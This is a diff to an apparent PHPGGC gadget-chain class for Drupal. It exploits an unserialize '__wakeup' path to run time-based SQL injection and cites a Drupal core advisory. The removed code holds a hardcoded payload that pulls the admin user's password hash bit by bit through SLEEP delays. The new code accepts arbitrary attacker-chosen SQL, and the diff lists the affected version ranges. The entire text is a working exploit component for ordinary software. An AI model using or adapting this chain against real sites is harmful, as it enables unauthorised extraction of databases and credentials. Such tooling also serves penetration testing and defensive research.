@@ -2,13 +2,13 @@
 
 namespace GadgetChain\Drupal;
 
-class SQLI2 extends \PHPGGC\GadgetChain\SQLI\MySQLUnauthenticatedSQLI
+class SQLI2 extends \PHPGGC\GadgetChain\SqlInjection
 {
-    public static $version = '>= 8.0.0 < 10.5.9 || >= 10.6.0 < 10.6.7 || >= 11.0.0 < 11.2.11 || >= 11.3.0 < 11.3.7';
+    public static $version = '>= 9.4.2 < 10.5.9 || >= 10.6.0 < 10.6.7 || >= 11.0.0 < 11.2.11 || >= 11.3.0 < 11.3.7';
     public static $vector = '__wakeup';
     public static $author = 'hsw109';
     public static $information = 'Advisory: https://www.drupal.org/sa-core-2026-002
-    Time-based SQLI to directly extract anything in database, change the $expression query below on purpose';
+    Time-based SQLI to directly extract anything in database';
 
     public function generate(array $parameters)
     {
@@ -40,11 +40,12 @@ class SQLI2 extends \PHPGGC\GadgetChain\SQLI\MySQLUnauthenticatedSQLI
                                     'table' => 'users_field_data',
                                     'alias' => 'u',
                                     'all_fields' => true,
+                                    'arguments' => [],
                                 ]
                             ],
                             [
                                 'e' => [
-                                    'expression' => 'IF(ASCII(SUBSTRING((SELECT pass FROM {users_field_data} WHERE uid=1 LIMIT 1),1, 1)) > 0 , SLEEP(5), 0)',
+                                    'expression' => $parameters['sql'],
                                     'alias' => 'e',
                                     'arguments' => []
                                 ]
